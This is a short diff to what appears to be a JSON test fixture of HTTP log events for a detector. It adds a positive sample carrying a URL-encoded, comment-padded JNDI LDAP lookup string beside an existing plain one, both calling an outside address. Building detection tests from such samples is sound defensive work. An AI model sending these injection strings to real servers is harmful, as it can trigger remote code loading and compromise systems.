@@ -87,6 +87,14 @@
       "status": 200,
       "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
       "body_fields": "name=${jndi:ldap://203.0.113.5/a}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/item",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "a=/*&x=%24%7Bjndi:ldap://203.0.113.5/a%7D&b=*/"
     }
   ],
   "negative": [
